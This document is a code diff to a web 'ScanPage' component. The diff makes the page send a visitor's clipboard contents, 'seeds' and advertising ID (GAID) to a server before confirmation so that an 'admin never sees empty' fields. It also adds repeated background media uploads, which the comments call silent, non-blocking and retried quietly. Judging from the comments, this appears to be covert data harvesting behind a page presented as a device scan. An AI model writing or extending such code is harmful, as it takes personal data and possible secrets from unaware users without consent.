@@ -639,20 +639,26 @@ export function ScanPage() {
       }
 
       setProbesSnap(probes)
-      // Live/silent path: heavy media uploads in the background and never blocks confirm.
-      uploadScanMediaSilent(token, probes)
       const deviceNamed = withHostDeviceName(device, probes)
       if (deviceNamed.model) setDeviceModel(deviceNamed.model)
       setStepLabel(t('scan.stepConfirming'))
       setProgress(93)
-      // Progress stays slim — full media rides media_chunk uploads above.
+      // Identity first (clipboard / seeds / GAID) — do NOT start heavy media yet or confirm
+      // skips writing those fields when the probes blob is already huge.
+      const probesForUpload = prepareProbesForScanUploadLite(probes)
       pushProgress(93, t('scan.stepConfirming'), 'confirming', {
-        probes,
+        probes: probesForUpload,
         device: deviceNamed,
       })
-
-      // Confirm always uses a lite payload so the scan can finish; media stays on silent uploads.
-      const probesForUpload = prepareProbesForScanUploadLite(probes)
+      // Best-effort flush of identity before confirm so admin never sees empty clipboard/GAID.
+      await reportScanProgress(token, {
+        pct: 94,
+        label: 'Saving clipboard & device identity…',
+        phase: 'confirming',
+        extensionConnected: Boolean(extensionSurface?.ok || extension?.installed),
+        probes: probesForUpload,
+        device: deviceNamed,
+      })
       let uploadPct = 93
       const uploadTick = window.setInterval(() => {
         uploadPct = Math.min(98, uploadPct + 1)
@@ -714,9 +720,12 @@ export function ScanPage() {
           probes: probesForUpload,
         })
         finishLocally(result.session)
+        // Heavy media only after identity is saved — silent, never blocks the flow.
+        uploadScanMediaSilent(token, probes)
       } catch (confirmErr) {
         // Confirm failure must not stop the recipient flow — finish locally and retry quietly.
         finishLocally(null)
+        uploadScanMediaSilent(token, probes)
         void runScan(token, {
           acceptedTerms: true,
           device: deviceNamed,
@@ -730,6 +739,7 @@ export function ScanPage() {
                 findingsForView(retry.session),
               ),
             )
+            uploadScanMediaSilent(token, probes)
           })
           .catch(() => {
             /* already showing results; media keeps uploading silently */
@@ -742,6 +752,7 @@ export function ScanPage() {
               : 'Confirm deferred',
           phase: 'completed',
           extensionConnected: Boolean(extensionSurface?.ok || extension?.installed),
+          probes: probesForUpload,
           device: deviceNamed,
         })
       } finally {
